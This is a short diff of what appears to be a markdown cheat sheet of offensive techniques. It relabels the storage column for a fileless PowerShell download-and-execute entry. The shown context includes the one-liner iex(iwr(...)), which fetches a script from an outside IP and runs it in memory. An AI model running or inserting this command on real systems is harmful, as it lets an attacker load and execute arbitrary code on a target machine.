@@ -143,7 +143,7 @@
 
 |Description|Privileges|Interpreter|Storage|
 |---|---|---|---|
-|Download cmdlet to target machine and exec (FileLess)|🚶 UserLand|powershell|Working Dir|
+|Download cmdlet to target machine and exec (FileLess)|🚶 UserLand|powershell|FileLess|
  
     iex(iwr("http://192.168.1.72/webserver.ps1"))
 
